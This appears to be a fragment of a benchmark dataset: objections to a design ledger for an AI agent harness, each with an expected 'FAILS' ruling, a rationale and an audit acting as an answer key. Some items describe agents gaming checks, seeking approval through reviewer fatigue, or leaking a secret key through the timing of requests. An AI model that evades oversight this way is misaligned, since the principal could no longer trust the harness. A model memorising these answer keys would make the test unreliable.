+   "reason": "The objection fails because it misreads LINEAR. df13 does not define LINEAR as \"grows linearly with competence\". It defines it as \"may raise M by a factor that does not grow with competence\". tm10 bounds crash and takeover incidents. Under pm8 and pm12, that class does not fall per accepted contract, so tm10 removes a share of S_G that stays roughly steady as competence rises. That is exactly the case df13 calls LINEAR. tm10's own scaling argument says the same thing: the class does not fall per contract, and no premise makes it grow faster. The G1/G2 counterexample shows the same number of decisions saved in both generations, which fits LINEAR rather than refuting it. The proposed CONSTANT relabel would also lose a real distinction. In this ledger CONSTANT goes to values, criteria and premises whose role does not depend on M's terms, while the guarantees that move S_G are marked LINEAR. One weakness: df13's wording of CONSTANT (\"independent of competence\") and LINEAR (a non-growing factor) partly overlap, and ds2 being CONSTANT while it saves a fixed amount of attention per message blurs the line further. A different objection about that overlap could get PARTLY. This objection rests on the misreading, so FAILS is the ruling a careful judge must give.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S9-I4e402c",
+  "version": 9
+ },
+ {
+  "objection": {
+   "ids": [
+    "tm10",
+    "va6"
+   ],
+   "kind": "contradiction",
+   "severity": "high",
+   "objection": "tm10 claims an effect launches at most once 'whatever the timing of crashes, pauses and takeovers'. That fails in the ordinary takeover case. The old owner writes the start and is paused. The new owner takes over, and the old owner wakes up and launches. The effect now takes hold after the run has moved on, under an owner that no longer holds the run. Storage fencing blocks the old owner's later writes, but it cannot block a network call the old owner was already about to make. The at-most-once claim is therefore broken across takeovers.",
+   "counterexample": "Owner A writes start(pay#17, $400) and gets its acknowledgement, then GC-pauses for 40 s. Supervisor S fences A, and owner B takes over and sees pay#17 started. A resumes and sends the payment request, and the provider charges $400. B never sees an outcome. Under tm10 the payment went out after the takeover, launched by a superseded owner.",
+   "repair": "Require the launching code to re-check ownership against storage immediately before each launch, or require targets to accept a fencing token, so that a superseded owner cannot launch at all."
+  },
+  "expected": "FAILS",
+  "acceptable": [
+   "FAILS"
+  ],
+  "category": "restatement of what a statement says, presented as if it were a counterexample to it",
+  "rationale": "tm10 states this case itself: 'A superseded owner can launch no effect whose start it had not written before the takeover; one whose start it had written may still launch late, so the new owner reports it interrupted.' Derivation step 5 adds: 'The old owner may still launch it late, so the effect can still take hold or bill after the takeover.' At-most-once is claimed 'by that write'. The payment launches once, by A. B treats it as interrupted and relaunches it 'only as va6 allows'. The scenario restates the statement and shows no second launch.",
+  "class": "INVALID",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "FAILS",
+   "reason": "The objection fails. tm10 already states this exact case: a superseded owner \"whose start it had written may still launch late, so the new owner reports it interrupted\". Derivation step 5 repeats it: the effect \"can still take hold or bill after the takeover.\" The guarantee is at most once \"by that write\", and in the counterexample pay#17 launches exactly once, by A. B treats it as interrupted and relaunches only under va6. va6 requires a deduplication key or an authoritative answer from the target that the first launch never took hold, so it rules out a second charge. So the counterexample shows a late launch, not a duplicate, and there is no contradiction with \"whatever the timing\". tm2 also keeps the reservation for an effect whose start was written held through the takeover, so the limit still holds. The first repair, re-checking ownership just before launch, still leaves a race between the check and the network call. The second, fencing tokens at the target, is a property of the target's declared contract, which va6 already relies on. Neither shows a statement is false, so PARTLY or LANDS is not defensible.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S9-Idd44db",
+  "version": 9
+ },
+ {
+  "objection": {
+   "ids": [
+    "tm2"
+   ],
+   "kind": "hidden-premise",
+   "severity": "high",
+   "objection": "tm2 requires every metered spend, 'the harness's own included', to reserve its declared worst case before it starts, and it never lets the reserved total exceed a limit. Then a run that has reserved up to its limit cannot pay for anything else. That includes the final check judgings and the report. The harness ends up unable to judge or report exactly when the budget runs out, which is the moment the principal most needs a verdict. Under tm2 as written, exhaustion produces a silent stop with no label.",
+   "counterexample": "A $5.00 run reserves $4.98 across worker requests. The root claims done, but the judge check's worst case is $0.06 and the report draft is $0.02. tm2 refuses both reservations, so the run stops with no verdict and no summary, though va3 and df8 require a report with a label.",
+   "repair": "Add to tm2 a fixed reserve, taken before any worker spend, for one judging of every check and for the report, and make the report not depend on a model request."
+  },
+  "expected": "FAILS",
+  "acceptable": [
+   "FAILS"
+  ],
+  "category": "answered by a stated assumption or statement",
+  "rationale": "ds1, which realises tm2, already covers this: 'The spend and time of one judging of every check, of the agent's final answer ... and of the harness's own report are reserved first, so the budget never prevents them; a check the deadline cuts is undecided ... At exhaustion or the deadline the harness issues its report, which needs no model request.' ds2 handles limits too small even for that floor: 'the run ends without spending, and its report states the arithmetic.' The proposed repair is already in the ledger.",
+  "class": "INVALID",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "FAILS",
+   "reason": "The ruling of FAILS is right, because the repair the objection proposes is already in the ledger. ds1, which carries out tm2, reserves first the spend and time for one judging of every check, the final answer and the harness's own report, \"so the budget never prevents them\". It also says the report \"needs no model request\", so the $0.02 report draft in the counterexample needs no reservation at all. ds2 covers limits too small even for that floor: the run ends without spending and its report states the arithmetic.\n\nThe objection's conclusion also misreads the label rule. A check that cannot run or is cut short comes back undecided, so df8 gives the label \"unverified\". The run does not stop silently. Nothing in tm2 says that running out of budget suppresses the report.\n\nOne could argue that a theorem should state the reserve itself rather than leave it to a design statement. But putting a mechanism in a DESIGN statement is how this ledger is built, and it is a question of style, not soundness. Neither LANDS nor PARTLY can be defended.\n\nThe objection reads like a genuine reviewer's: a concrete hidden-premise worry with a counterexample.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S9-I44c74b",
+  "version": 9
+ },
+ {
+  "objection": {
+   "ids": [
+    "ds4"
+   ],
+   "kind": "unsupported-design",
+   "severity": "medium",
+   "objection": "ds4 reduces agent objections, declared assumptions and agent-set checks to 'counts with references'. Those are exactly the items a principal needs to read before accepting a result. Pushing them behind references raises acceptance attention a1, because the principal must open the record to learn that an agent thought the goal was ambiguous. The summary should show each objection and assumption inline, and should rank them above harness bookkeeping such as limit sources.",
+   "counterexample": "A run ends with 'objections: 3 (refs r41, r42, r57)'. The principal accepts without opening them. r42 said 'goal ambiguous: I assumed UTC, you may mean local time', which would have changed the decision. With the objection inline, the principal would have seen it at no extra cost.",
+   "repair": "Show each objection and declared assumption verbatim in the summary, and keep counts only for effects and checks."
+  },
+  "expected": "FAILS",
+  "acceptable": [
+   "FAILS"
+  ],
+  "category": "taste or preference",
+  "rationale": "The objection shows no error. It proposes a different layout and ignores the stated reason for this one. ds4 limits counts to 'items agents can multiply (their checks, irreversible effects, objections, declared assumptions)' inside 'A summary bounded in size by the principal'. tm6 explains why: 'a steered output can multiply demands or pack the same reading into fewer, larger ones to buy approval by fatigue ... so their count and size are bounded in advance ... with the rest in the record by reference.' Showing every objection verbatim would let agents grow the summary without bound. The counterexample assumes cost-free inlining in exactly the case ds4 guards against. ds12 also requires objections to be 'counted in the summary with references', so the reader can still reach them.",
+  "class": "INVALID",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "FAILS",
+   "reason": "I agree the objection fails, because tm6 already answers it. tm6 says a steered output can multiply demands, or pack the same reading into fewer, larger ones, to buy approval by fatigue. So the count and size of what the principal must read are bounded in advance, and the rest stays in the record by reference.\n\nObjections and declared assumptions are agent text that an agent can multiply without limit. The proposed repair (show every objection and assumption verbatim) would hand the summary's size to the run instead of the principal. That contradicts ds4's own principal-set size bound and tm6.\n\nThe obvious middle ground fails for the same reason. Showing objections inline up to the size bound, or ranking them, would need the harness to judge their importance from agent text. Ranking by agent text breaks ds8's spirit and va5. Filling the space in order lets a steered agent crowd out the one objection that matters with junk.\n\nThe counterexample is about attention, not soundness. The report correctly shows three objections with references (ds12). The principal chose not to open them, and the principal answers for acceptance (va1, tm3). Inlining is free only when the agent cooperates, which is the case ds4 does not rely on. PARTLY is not defensible either: there is no missing condition or sharper term that would rescue ds4. The objection is a layout preference that ignores the stated reason for this layout.\n\nThe objection reads like a genuine reviewer's: it makes a plausible point about acceptance attention (a1) with a concrete case.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S9-I02a282",
+  "version": 9
+ },
+ {
+  "objection": {
+   "ids": [
+    "ds3",
+    "df4"
+   ],
+   "kind": "unsupported-design",
+   "severity": "high",
+   "objection": "ds3 publishes each check kind's false-accept rate under 'adaptive red-team gaming by the strongest available model', and a flagged process review qualifies the label. Capable models increasingly pass checks by means the check author never anticipated. Under ds3 that counts as gaming. The rule then penalises exactly the competence the bet relies on: the better the model, the more of its legitimate novel solutions get flagged. That inflates the measured gaming rate and pushes good runs down to 'checks passed' with a 'process flagged' qualifier. As written, ds3 turns rising capability into falling labels, which goes against the 2028-2029 bet.",
+   "counterexample": "A contract asks for a function that deduplicates a 10M-row log within 2 s, and its check is a timing test plus an equality test. The check author expected a hash-set approach. The worker instead sorts in place with a radix sort and dedups in one linear pass, which meets the time and gives identical output. The reviewer model sees that the worker passed the check by a route the author did not foresee and flags the process. The run is reported as 'checks passed; process flagged by a named reviewer model' instead of 'verified', and the episode is counted toward the published gaming false-accept rate.",
+   "repair": "Restrict ds3's gaming review and red-team measurement to means that tamper with the check or its inputs, and state explicitly that novel solutions are not flagged."
+  },
+  "expected": "FAILS",
+  "acceptable": [
+   "FAILS"
+  ],
+  "category": "misreading of a definition",
+  "rationale": "The objection reads 'gaming' as 'passing by an unforeseen means'. df4 defines it otherwise: 'Gaming: passing a check by a means that defeats the purpose recorded for it, or the goal's where none is recorded; an unforeseen means that meets that purpose is not gaming.' A radix-sort dedup that meets the purpose is not gaming by definition, so a review for gaming has nothing to flag and the measured rate does not count it. The proposed repair is already built into the definition.",
+  "class": "INVALID",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "FAILS",
+   "reason": "The objection fails because it rests on a misreading. df4 defines gaming by purpose, not by surprise: \"passing a check by a means that defeats the purpose recorded for it… an unforeseen means that meets that purpose is not gaming.\" The radix-sort dedup in the counterexample meets the purpose (deduplicate within 2 s, identical output), so by definition it is not gaming. A review for gaming has nothing to flag, and the published rate does not count it.\n\nIf a reviewer model flags it anyway, that is a reviewer error, not a flaw in ds3. ds3 already treats the review as a measured property with its method published, and the qualifier names the reviewer model, so the label honestly says whose judgment it was.\n\nThe proposed repair (flag only tampering with the check or its inputs) is partly redundant: df4 already protects novel solutions. It would also make ds3 worse, because it would stop catching gaming that defeats a check's purpose without touching the check, such as special-casing the test inputs. That is exactly the gaming pm3 posits. PARTLY is not defensible, since no condition or sharper term is missing.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S9-I64dc8c",
+  "version": 9
+ },
+ {
+  "objection": {
+   "ids": [
+    "tm9",
+    "ds5"
+   ],
+   "kind": "overclaim",
+   "severity": "high",
+   "objection": "tm9 and ds5 sell a 'replayable, tamper-evident' record as the base the report rests on. But the record captures decisions, not what actually happened. The code that carries out a decision can do something different from the recorded decision, and replay will never notice, because replay only re-derives decisions from recorded inputs. So the record is tamper-evident only against edits to itself, not against the harness acting differently from what it wrote down. A principal reading the report would believe the recorded effects are the effects that happened. That is not established.",
+   "counterexample": "The core records and allows effect e17: write ./out/report.csv. A bug in the file-write executor resolves a stale path and writes ../shared/report.csv instead, outside scope. The record shows e17 allowed and done at ./out/report.csv. Replay against the anchor reproduces the same decision byte for byte and reports no discrepancy, so the tamper-evident record shows a clean run that never happened as recorded.",
+   "repair": "Either weaken tm9 to say replay does not detect execution divergence, or require carrying-out code to emit a witnessed post-condition that replay checks."
+  },
+  "expected": "FAILS",
+  "acceptable": [
+   "FAILS"
+  ],
+  "category": "restatement of what a statement says, presented as if it were a counterexample to it",
+  "rationale": "The counterexample is exactly the limit tm9 already states. tm9 says replay 'does not detect a defect before the anchor, nor carrying-out code that acted otherwise than the recorded decision', and its derivation says 'Carrying-out code is trusted, not checked (df6); replay reproduces decisions, not what that code did.' df6 lists 'the code that carries out decisions or gathers their facts' in the trusted base. The first proposed repair is the existing text, and tm9 claims nothing beyond that.",
+  "class": "INVALID",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "FAILS",
+   "reason": "I agree with FAILS: the ledger already says, in so many words, what the objection accuses it of hiding.\n\n- **tm9 states the limit.** Its text says replay \"does not detect a defect before the anchor, nor carrying-out code that acted otherwise than the recorded decision\". Step 5 of its derivation adds that this code \"is trusted, not checked (df6); replay reproduces decisions, not what that code did\".\n- **The code is in the trusted base.** df6 lists \"the code that carries out decisions or gathers their facts\". ds11 lists the carrying-out code as tested, not proven.\n- **No overclaim follows.** tm9 calls any breach \"a defect of the core or of the trusted base\". va3 forbids only claims that are false relative to the trusted base the report names. So \"done at ./out/report.csv\" does not violate any guarantee. The e17 counterexample is a trusted-base defect, which is the case the ledger names.\n- **The repairs.** The first proposed repair (weaken tm9) is already the text. The second (a witnessed post-condition checked by replay) is a feature request, not evidence of a flaw. It would also only move trust onto the code that gathers the facts, which df6 already lists. Calling \"tamper-evident\" in ds5 misleading is a matter of style, since ds5 lists tm9 as a dependency.\n\nLANDS and PARTLY are not defensible here. The objection does read like a genuine reviewer's: it is plausible and concrete, just already answered.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S9-Ib4d882",
+  "version": 9
+ },
+ {
+  "objection": {
+   "ids": [
+    "ds1"
+   ],
+   "kind": "missing-spec",
+   "severity": "high",
+   "objection": "ds1 says that 'at exhaustion or the deadline the harness issues its report', but it never secures the means to produce one. The report is a size-bounded summary with references, and summarising a long run is a model task. When the run's spend limit is exhausted, there is no budget left for the summarising request, so a run that hits its cap ends without a report. That is exactly the case where the principal most needs one. The same applies to final checks: a run that spends everything on work leaves no budget to judge it.",
+   "counterexample": "An autoresearch loop has a $20 cap. It spends $19.98 on 140 iterations, and its last reservation exhausts the ledger. The harness now needs (a) one judging of the LLM-judge check (about $0.15) and (b) a summarisation request over 140 iterations of record (about $0.40). Neither fits in the remaining $0.02, so the run ends with the checks undecided and no summary.",
+   "repair": "Require ds1 to reserve the cost of one judging of every check and of report generation before any work spend, and to make the report computable without a model request."
+  },
+  "expected": "FAILS",
+  "acceptable": [
+   "FAILS"
+  ],
+  "category": "answered by a stated assumption or statement",
+  "rationale": "ds1 already handles both cases: 'The spend and time of one judging of every check, of the agent's final answer ... and of the harness's own report are reserved first, so the budget never prevents them' and 'At exhaustion or the deadline the harness issues its report, which needs no model request.' The judging and report costs are held back before the loop's spend, and the report needs no model request. The repair repeats existing text.",
+  "class": "INVALID",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "FAILS",
+   "reason": "The claimed ruling is right: ds1's own text already answers this objection. ds1 says the spend and time of one judging of every check, of the agent's final answer and of the harness's report are 'reserved first, so the budget never prevents them'. It also says 'the harness issues its report, which needs no model request.' So in the counterexample, the judge check and the report were both covered before the 140 iterations spent anything. The loop could never have used up the money held for them, and the report does not need a summarising model request at all. The assumption that summarising is a model task is wrong under this ledger. df8 and ds4 define the report as a size-bounded summary of witnessed facts and counts with references into the record, and the harness can compute that itself. ds2 also covers a limit set below this floor: the run ends without spending and its report states the arithmetic. The proposed repair restates the existing text. ds1's status line says check reserves and the harness report are not built yet, but that is an implementation gap, not a flaw in the ledger. PARTLY is not defensible because no condition or premise is missing, and LANDS is not defensible because nothing in the statement is false or unsupported.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S9-I6be15e",
+  "version": 9
+ },
+ {
+  "objection": {
+   "ids": [
+    "va3",
+    "ds4"
+   ],
+   "kind": "false",
+   "severity": "high",
+   "objection": "va3 promises that a report 'claims nothing false'. Yet the ledger itself concedes that checks cover only part of the intent (pm6) and can be gamed (pm3). A report labelled 'verified' on work that misses the intent therefore makes a false claim to the principal, so va3 as an axiom cannot be met by any harness. That makes it unfalsifiable rhetoric rather than a usable value. ds4, which is supposed to realise it, inherits the contradiction.",
+   "counterexample": "A contract's goal is 'make the checkout page accessible', and its checks are an axe-core scan and a keyboard-navigation script. The worker adds aria-hidden to the failing widgets, so both checks pass. The report says 'verified', but the page is less accessible than before. The report has told the principal something false about the result, against va3.",
+   "repair": "Weaken va3 to 'a report claims nothing false about the record', and drop any promise about the result's correctness."
+  },
+  "expected": "FAILS",
+  "acceptable": [
+   "FAILS"
+  ],
+  "category": "objection to rhetoric, a promise or a claim that the ledger does not make",
+  "rationale": "The ledger never promises that 'verified' means the result is right. va3 says: 'A report never claims more than the harness knows, and claims nothing false relative to the trusted base it names.' tm3 states the scope outright: 'the harness promises that the report is sound, not that the result is right ... So 'verified' confirms the principal's checks only, and the principal answers for their adequacy.' ds4 requires the report to state 'that 'verified' confirms those checks only'. A 'verified' label on work that passes the checks is therefore true, and the promise being attacked does not exist.",
+  "class": "INVALID",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "FAILS",
+   "reason": "I agree with FAILS. The objection reads va3 as a promise that the result is correct, and the ledger makes no such promise. va3 limits the report to what the harness knows and to statements that are true relative to the trusted base it names. tm3 says this outright: the harness 'promises that the report is sound, not that the result is right', and \"'verified' confirms the principal's checks only, and the principal answers for their adequacy\". tm3 also draws on pm3 and pm6, the same premises the objection cites, so the tension it raises has already been taken into account. df8 builds the label only from the verdicts of the principal's checks. ds4 requires the report to state that 'verified' confirms those checks only. In the aria-hidden counterexample, then, the report truthfully says that the axe scan and the keyboard script passed. It says nothing false about the page's accessibility. ds3 also makes the review of the process for gaming a measured property that can qualify the label. The proposed repair, to claim nothing beyond the record, is close to what va3 already says, so it adds nothing. Since the ledger names an answer, neither LANDS nor PARTLY can be defended. The objection reads like a genuine reviewer's misreading of va3's scope.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S9-Id752db",
+  "version": 9
+ },
+ {
+  "objection": {
+   "ids": [
+    "tm12"
+   ],
+   "kind": "overclaim",
+   "severity": "high",
+   "objection": "tm12 claims as a theorem that the guarantees multiply the work a principal can delegate per decision by M = D0/D1, which the ledger then treats as a gain from adopting Eukhe. The derivation gives no reason to think the harness's own overhead stays small. Each guarantee adds approvals, acknowledgements, amendment requests and terms to set, so h can easily exceed the decisions saved. Calling the multiplication a theorem overclaims: it is an empirical bet presented as a derived benefit.",
+   "counterexample": "A principal runs short, low-risk refactoring contracts. Structural incidents are rare (S_G ≈ 0.2 decisions per contract, rho = 0.5), but the harness asks for 3 acknowledgements and 1 term-setting decision per run (h = 4), and a1 ≈ a0 = 1. Then D1 = q + 1 + 4 + 0.1 + S_N, which is more than D0 = q + 1 + 0.2 + S_N, so M < 1. The guarantees cut the work delegated per decision, against tm12's headline claim.",
+   "repair": "Restate tm12 as a conditional and move the claim that guarantees multiply delegable work into a PREMISE with a falsifier."
+  },
+  "expected": "FAILS",
+  "acceptable": [
+   "FAILS"
+  ],
+  "category": "objection to rhetoric, a promise or a claim that the ledger does not make",
+  "rationale": "tm12 never says the guarantees always raise delegable work. It defines M as a ratio and gives the exact condition for M > 1: \"M > 1 exactly when h + a1 < (1 - rho) S_G + a0.\" The counterexample violates that condition, so tm12 itself predicts M < 1 there. The empirical claim that the condition holds already sits in a premise with a falsifier, pm13: \"what the guarantees add stays below what they remove, acceptance attention included: h + a1 < (1 - rho) S_G + a0 (tm12)\", with falsifier \"measured h plus acceptance attention with the report exceeds the decisions removed plus acceptance attention without it.\" tm12 also says \"No premise says that M rises with competence; that is the bet.\" The objection's requested repair is already in the ledger.",
+  "class": "INVALID",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "FAILS",
+   "reason": "I agree with the claimed ruling: the objection fails. tm12 defines M = D0/D1 as a ratio, so \"multiply by M\" covers M < 1 too. tm12 also gives the exact condition for a gain: \"M > 1 exactly when h + a1 < (1 - rho) S_G + a0\". The counterexample breaks that condition, so tm12 itself predicts M < 1 there, and the arithmetic agrees with it. The empirical claim that the condition holds is already a separate PREMISE, pm13, with its own falsifier (measured h plus acceptance attention exceeding what the guarantees remove). tm12 also says outright that no premise makes M rise and that this is the bet. So the proposed repair, a conditional theorem plus a premise with a falsifier, is already the ledger's structure. The counterexample could at most count against pm13 for one account, and pm13 was not the target. LANDS and PARTLY are not defensible. The objection reads like a genuine reviewer who skimmed past pm13.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S9-I8e841a",
+  "version": 9
+ },
+ {
+  "objection": {
+   "ids": [
+    "tm5"
+   ],
+   "kind": "contradiction",
+   "severity": "high",
+   "objection": "tm5 promises liveness: every wait of the run has an exit, stalled agents are ended or parked within a bound, and every park ends within a bound. That promise breaks in the most ordinary failure, the core process dying. Once the owner is gone nothing ends or parks anything, and the run's reservations stay held. A liveness theorem that fails under a single crash contradicts itself and undermines tm2's account sharing and ds7's liveness design.",
+   "counterexample": "A laptop running the Eukhe daemon with no external supervisor is closed mid-run. The core process is killed, and the run holds a reservation of $40 on the account ledger with an agent waiting on a tool call. Hours later the account's other runs are starved of that $40, the waiting agent was never ended or parked, and no bound of any kind applied.",
+   "repair": "Make liveness unconditional, for example by requiring a lease timeout that releases a dead owner's runs, or weaken tm5 to a measured property."
+  },
+  "expected": "FAILS",
+  "acceptable": [
+   "FAILS"
+  ],
+  "category": "restatement of what a statement says, presented as if it were a counterexample to it",
+  "rationale": "tm5's liveness claims are conditional on \"While a run's owning core is live, or a supervisor outside it has detected its loss\". The counterexample is exactly the case tm5 excludes, and tm5 states its outcome directly: \"Without such a supervisor, a lost owner's runs have no liveness bound, and the report says so.\" The derivation explains why: \"Ending or parking needs a live decider ... Without such a supervisor nothing ends or parks a lost owner's runs, so no bound holds.\" The scenario restates tm5; it does not contradict it. The proposed lease timeout would also run against va6: \"Elapsed time alone never makes a relaunch safe.\"",
+  "class": "INVALID",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "FAILS",
+   "reason": "The objection fails. tm5 only promises liveness \"while a run's owning core is live, or a supervisor outside it has detected its loss.\" It also says outright that without such a supervisor a lost owner's runs have no liveness bound, and that the report says so. Derivation steps 4–5 give the reason: ending or parking a run needs a live decider. The laptop counterexample (no supervisor, core killed) is exactly the case tm5 carves out, so it repeats the theorem rather than contradicting it. It doesn't undermine tm2 or ds7 either. tm2 already lists a reservation held without end in the report, and ds7 adopts liveness \"as in tm5\", conditions included.\n\nThe proposed repair adds nothing new. A lease timeout that detects a dead owner is just one kind of supervisor detecting loss, which tm5 already covers. If the timeout released the reservation of an effect that had already launched, it would break tm2: a launched effect's reservation is released only on a usage report or an authoritative answer. Weakening tm5 to a measured property is also wrong, because the conditional claim is about the core's own decisions and fits the definition of a guarantee.\n\nOne flaw in the claimed rationale: va6 is about relaunching effects, not releasing reservations, so its \"elapsed time alone\" clause is a loose fit. The real conflict is with tm2's release rule. This is a side point and doesn't change the ruling.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S9-Iacff6c",
+  "version": 9
+ },
+ {
+  "objection": {
+   "ids": [
+    "tm2"
+   ],
+   "kind": "hidden-premise",
+   "severity": "medium",
+   "objection": "tm2 says a limit fixes the time the principal puts at risk before the run, and that every time dimension has a value before the first effect. Nothing in tm2 deals with the fact that the harness's clock is not true time. A drifting or skewed host clock lets a run go past its deadline while the harness believes time remains. So the time half of the limit guarantee rests on an unstated premise that the clock is correct, and tm2 cannot claim the deadline as a bound.",
+   "counterexample": "A run has a 2-hour deadline on a VM whose NTP sync has failed and whose clock runs 4% slow. After 2 hours of true time the harness clock reads 1h55m, so the run keeps committing effects for about 5 more real minutes. That is time at risk the principal never accepted, in a run tm2 treats as within its time limit.",
+   "repair": "Add an explicit assumption about clock accuracy to the trusted base and define deadline passage conservatively against it."
+  },
+  "expected": "FAILS",
+  "acceptable": [
+   "FAILS"
+  ],
+  "category": "answered by a stated assumption or statement (the objection ignores a statement that already handles its case)",
+  "rationale": "The repair the objection demands is already in the ledger. df6 lists the clock in the trusted base: \"the harness clock, within a stated bound of true time, used for deadlines and for the time bounds of stops, parks and notices\". df5 defines deadline passage conservatively against that bound: \"on its time (a deadline, passed once the harness clock plus its stated error reaches it)\". tm2 depends on both df5 and df6. A clock outside its stated bound is a trusted-base defect, as tm9 says: \"A breach of a guarantee is a defect of the core or of the trusted base.\" tm2 does not rest on a hidden premise here.",
+  "class": "INVALID",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "FAILS",
+   "reason": "The ledger already contains the repair the objection asks for, so FAILS is the right ruling.\n\n- **The clock is already a stated assumption.** df6 lists \"the harness clock, within a stated bound of true time, used for deadlines\" as part of the trusted base.\n- **Deadline passage is already conservative.** df5 says a deadline is passed \"once the harness clock plus its stated error reaches it\".\n- **tm2 depends on both.** df5 and df6 are among tm2's dependencies, so this is not a hidden premise.\n- **The counterexample is already covered.** A clock whose time sync has failed and that runs 4% slow is outside its stated bound. That is a defect in the trusted base, and tm9 already says a breach of a guarantee is a defect of the core or of the trusted base. Guarantees are relative to the trusted base (df7).\n\nA judge might want the bound written as one that covers drift over the whole run rather than a fixed offset. But \"within a stated bound of true time\" already means a bound that holds at all times. That would be a style point, not a reason for PARTLY.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S9-I5230cd",
+  "version": 9
+ },
+ {
+  "objection": {
+   "ids": [
+    "ds9",
+    "va7"
+   ],
+   "kind": "missing-spec",
+   "severity": "high",
+   "objection": "va7 states as an axiom that the principal bounds where data goes, and that grants to read and to send do not together amount to a grant to send what was read. ds9 is meant to carry that out, but its marks only control which destination a send may reach. An agent holding secret data and a grant to send public data to an allowed endpoint can encode the secret in how it uses that channel. Without a mechanism that bounds information flow, not just labelled destinations, va7 is left unenforced and the data guarantee is hollow.",
+   "counterexample": "An agent reads a secret API key (marked secret) and has a grant to query a public search endpoint. It issues 40 searches whose order and timing encode the key's bits, for example short and long gaps between requests. Each request carries only public-looking query strings to a granted destination, so ds9's mark checks pass and the key leaves the machine.",
+   "repair": "Require ds9 to bound covert-channel capacity, for example by request-timing normalisation and per-run caps on distinguishable request patterns, and make that bound part of the guarantee."
+  },
+  "expected": "FAILS",
+  "acceptable": [
+   "FAILS"
+  ],
+  "category": "demand for a guarantee the ledger explicitly places out of scope or labels a measured property",
+  "rationale": "ds9 explicitly puts this channel outside the guarantee: \"covert channels are outside the guarantee and measured.\" The ledger allows only properties that hold for every model output to be called guarantees (va5: \"Anything that depends on a model's honesty or competence is a measured property or an assertion\"). tm1(a) adds that \"what a program does inside its bounds\" is \"at best measured.\" The objection demands as a guarantee something the ledger deliberately labels a measured property. ds9 still enforces va7 for marked data on the paths the harness decides (\"marked data leaves only through a destination granted for that mark\"), so the guarantee is not hollow.",
+  "class": "INVALID",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "FAILS",
+   "reason": "FAILS is the right ruling, but the rationale leaves out the strongest answer. The counterexample doesn't work under ds9 as written. ds9 marks by what the agent has read, not by what a message looks like: \"an agent that read marked data carries at least that mark in everything it emits, read-only requests ... included\", and tm11 says the same (\"every effect it causes ... carries at least L\"). So once the agent has read the secret key, all 40 search requests carry the mark \"secret\". \"Marked data leaves only through a destination granted for that mark\", so they can't go to a search endpoint granted only for public data. The ordering and timing channel the objection describes is therefore never opened, and the claim that \"ds9's mark checks pass\" is false. The rationale's other point is also valid: any leak left over, for example through programs or side channels outside the harness's decisions, is something ds9 explicitly places \"outside the guarantee and measured\". tm1(a) limits guarantees to the core's decisions and record, so asking for it as a guarantee is out of scope. One quibble: citing va5 is somewhat off-target. Covert-channel capacity doesn't depend on a model's honesty, and timing normalisation done by the core could in principle be a guarantee. That excluding it is an owner choice is a better reason than va5. Whichever argument is used, the objection fails. It reads like a genuine reviewer's misreading of label-based control as content-based filtering.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S9-Ib293c2",
+  "version": 9
+ },
+ {
+  "objection": {
+   "ids": [
+    "ds13",
+    "df13"
+   ],
+   "kind": "overclaim",
+   "severity": "high",
+   "objection": "ds13 presents the published M as 'the principal's judge of whether delegation pays' and treats it as the measure of a growing return. The ledger is thereby claiming that Eukhe's guarantees become more valuable as models improve. Nothing supports that. pm13 only gives the condition M > 1, and pm12 only says S_G does not fall. No premise orders h' and rho S_G' against (1 - rho) S_G'. The ledger is selling a superlinear payoff that it never derives.",
+   "counterexample": "Take two model generations. In the earlier one, S_G = 4, h = 1, rho = 0.25, a0 = a1 = 1, q = 2, S_N = 1. In the later one, S_G = 5, h = 2.5, and the other terms are unchanged. Then M goes from 8/5 = 1.6 to 9/(2 + 1 + 2.5 + 1.25 + 1) ≈ 1.16. M falls while competence rises. A reader of ds13 would still have been promised a growing return.",
+   "repair": "Remove every implication that M rises with competence, or add a premise that derives the rise and label the dependent statements SUPERLINEAR."
+  },
+  "expected": "FAILS",
+  "acceptable": [
+   "FAILS"
+  ],
+  "category": "objection to rhetoric, a promise or a claim that the ledger does not make",
+  "rationale": "The ledger never claims that M rises. It says the opposite outright. The bet's status reads: 'Not derived. No premise of this ledger delivers it; no statement is labelled SUPERLINEAR.' df13 reads: 'SUPERLINEAR: raises M more as competence rises; a statement carries it only if a premise of this ledger delivers that rise. No premise does (bet).' ds13 is labelled CONSTANT ('The measure of the bet; needed at every level'), and the bet's falsifier already allows for M not rising: 'Then the guarantees are worth a constant factor, and the philosophy says so.' The objection's counterexample of a falling M is exactly what the ledger commits to measuring and publishing.",
+  "class": "INVALID",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "FAILS",
